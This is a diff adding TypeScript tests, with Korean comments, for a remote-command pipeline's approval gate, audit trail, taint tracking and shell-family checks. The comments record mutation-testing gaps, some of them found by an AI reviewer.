+    expect(await codeOf(p)).toBe('APPROVAL_UNAVAILABLE')
+    expect(d.audit.read('acme').map((r) => r.type)).toEqual(['security'])
+    expect(secOf(d, 'acme').code).toBe('APPROVAL_UNAVAILABLE')
+    expect(d.audit.read('operator-7')).toEqual([])
+  })
+
+  it('timeoutMs 계산이 던져도 결말이 남고 코드가 붙는다', async () => {
+    /**
+     * 계획 스니펫은 이 계산을 `try` **밖**에 뒀고, 그것을 되돌리는 mutant 를 나는
+     * 처음에 **의미상 no-op 이라고 판단해 셈에서 뺐다** — `intent.timeoutMs ??
+     * host.config.defaultTimeoutMs` 는 던질 수 없다고 봤다. 프로브가 그 판단을 뒤집었다:
+     * 던지는 getter 를 가진 intent 면 밖으로 뺀 판본은 **`begin` 만 남기고 코드 없는
+     * 오류를 흘린다.** 지금 판본은 `begin,end` 를 남기고 `INTERNAL` 을 붙인다(실측).
+     *
+     * A단계 실배선에서는 `Intent` 가 JSON 파싱으로만 오므로 getter 가 생기지 않는다.
+     * 그래도 지운다면 조용히 열린다 — 도달 불가능한 분기의 테스트를 남기는 이유다.
+     */
+    const d = deps()
+    const evil = {
+      kind: 'exec',
+      argv: ['df', '-h'],
+      get timeoutMs(): number {
+        throw new Error('getter 가 던진다')
+      },
+    }
+    expect(await codeOf(run(d, evil))).toBe('INTERNAL')
+    expect(types(d)).toEqual(['begin', 'end'])
+    expect(endOf(d).auditIncomplete).toBe(true)
+  })
+  it('성공했는데 end 쓰기가 거절되면 auditIncomplete 가 true 다', async () => {
+    // 성공 경로에서 결말 쓰기가 거절되면(체인 파손·디스크·테넌트 가드) 체인에는
+    // **결말 없는 begin** 이 남는다. 이 필드가 그 사실을 나르는 유일한 통로인데
+    // 아무 테스트도 읽지 않으면, 정작 빠진 그 한 짝만 아무도 통보받지 못한다.
+    const inner = createMemoryAuditSink(() => new Date(0))
+    const d = deps({
+      audit: {
+        append: (t, ev) => {
+          if (ev.type === 'end') throw new SentinelError('AUDIT_WRITE_FAILED', '디스크 가득')
+          return inner.append(t, ev)
+        },
+        read: (t) => inner.read(t),
+      },
+    })
+    const r = await run(d)
+    expect(r.structured.auditIncomplete).toBe(true)
+    expect(r.structured.exitCode).toBe(0)
+    expect(inner.read('local').map((x) => x.type)).toEqual(['begin'])
+  })
+})
+
+/**
+ * **라운드38 — Grok(`grok-4.5`) 이 새로 연 넷.**
+ *
+ * 앞의 27건을 막고 나서 다시 물었더니 **내 6축이 한 번도 보지 않은 자리**를 넷 짚었다.
+ * 공통점은 앞의 27건과 또 다르다 — 이번엔 **아무도 읽지 않는 출력**이다.
+ * `recentTaints`·`VetRecord`·미지원 셸 게이트·실패 경로의 taint 는 전부
+ * "만들어는 지는데 어느 단언도 열어 보지 않는" 값이었다.
+ *
+ * 넷 중 하나(#04)는 첫 측정에서 죽었지만 **엉뚱한 이유로** 죽었다 — 기존 테스트가
+ * `taintId === 't1'` 이라는 **id 순번**에 걸린 것이고, "실패한 실행은 taint 를 찍지
+ * 않는다" 는 계약은 여전히 아무도 보고 있지 않았다. 그래서 넷 다 여기서 못 박는다.
+ */
+describe('runPipeline — 아무도 읽지 않던 출력 (라운드38 · Grok)', () => {
+  const first = <T,>(a: readonly T[]): T => {
+    const x = a[0]
+    if (x === undefined) throw new Error('비어 있다')
+    return x
+  }
+
+  it('미지원 셸 계열이면 실행 전에 거부한다', async () => {
+    /**
+     * 설정 스키마가 `z.literal('posix-sh')` 라 **config 로는 도달할 수 없는 분기**다.
+     * 그래서 어떤 픽스처도 이 게이트를 지나지 않았고, 통째로 지워도 초록이었다.
+     * 인벤토리는 이음매이므로 다른 구현이 오면 그날 열린다 — B-5 테넌트 가드를
+     * 남겨 둔 것과 같은 이유로 못 박는다.
+     */
+    const base = deps()
+    let called = false
+    const d: PipelineDeps = {
+      ...base,
+      inventory: {
+        epoch: base.inventory.epoch,
+        list: (p) => base.inventory.list(p),
+        resolve: (p, ref) => {
+          const h = base.inventory.resolve(p, ref)
+          return { ...h, config: { ...h.config, shellFamily: 'powershell' as 'posix-sh' } }
+        },
+      },
+      adapter: {
+        exec: () => {
+          called = true
+          return Promise.resolve(raw())
+        },
+      },
+    }
+    expect(await codeOf(run(d))).toBe('SHELL_FAMILY_UNSUPPORTED')
+    expect(called).toBe(false)
+    // 실행 전 거부이므로 `begin` 은 없고 흔적만 남는다.
+    expect(types(d)).toEqual(['security'])
+  })
+
+  it('승인 요청이 최근 taint 이력을 싣는다', async () => {
+    /**
+     * 승인 화면의 값어치는 **직전 원격 출력이 이 명령의 근거였는지**를 사람이 볼 수
+     * 있다는 데 있다. 그 목록을 비우면 화면은 여전히 그럴듯하고 — 주입된 출력을 받아
+     * 만들어진 명령을 사람이 맥락 없이 승인한다. 이 필드를 읽는 단언이 없었다.
+     */
+    const seen: ApprovalRequest[] = []
+    const d = deps({
+      approver: {
+        request: (q: ApprovalRequest) => {
+          seen.push(q)
+          return Promise.resolve('accept' as const)
+        },
+      },
+    })
+    await run(d) // 먼저 한 번 돌려 taint 를 만든다
+    const before = first(d.taint.recent(1))
+    await run(d, DENIED) // 이건 승인을 거친다
+    const q = first(seen)
+    expect(q.recentTaints.map((t) => t.id)).toContain(before.id)
+    expect(q.recentTaints.length).toBeGreaterThan(0)
+  })
+
+  it('vet 도장에 판정 등급이 그대로 찍힌다', async () => {
+    /**
+     * `begin.decision` 과 `structured.decision` 은 못 박았지만 **`Vetted` 능력에 찍힌
+     * 등급**은 아무도 안 봤다. 감사는 `approved`, 도장은 `allow` 로 갈려 있어도 초록이다.
+     * 오늘은 어댑터가 `rec.decision` 을 쓰지 않아 잠복이지만, 쓰기 시작하는 날
+     * 승인 등급이 조용히 사라진다.
+     */
+    let stamped: string | undefined
+    const d = deps({
+      approver: { request: () => Promise.resolve('accept' as const) },
+      adapter: {
+        exec: (host, vetted) => {
+          stamped = vetRecordOf(vetted, host).decision
+          return Promise.resolve(raw())
+        },
+      },
+    })
+    const r = await run(d, DENIED)
+    expect(stamped).toBe('approved')
+    expect(r.structured.decision).toBe('approved')
+  })
+
+  it('실행이 실패하면 taint 를 찍지 않는다', async () => {
+    /**
+     * taint 는 **원격 출력이 실제로 들어왔다**는 표시다. 연결 실패·호스트키 거부는
+     * 드문 경로가 아니라 기대 경로인데, 거기서도 발급하면 이후 승인 화면의
+     * `recentTaints` 가 **실재하지 않은 오염**으로 채워진다.
+     *
+     * 이 계약을 처음 쟀을 때 mutant 는 죽었지만 죽인 것은 `taintId === 't1'` 이라는
+     * **id 순번**이었다 — 계약과 무관한 단언이다. 엉뚱한 이유로 죽는 mutant 는
+     * 계약을 검증하지 않는다.
+     */
+    const d = deps({ adapter: throwingAdapter(new SentinelError('SSH_CONNECT_FAILED', '연결 실패')) })
+    expect(await codeOf(run(d))).toBe('SSH_CONNECT_FAILED')
+    expect(d.taint.recent(5)).toEqual([])
+    // 결말은 남는다 — 실패했다고 증적이 사라지지는 않는다.
+    expect(types(d)).toEqual(['begin', 'end'])
+  })
+})
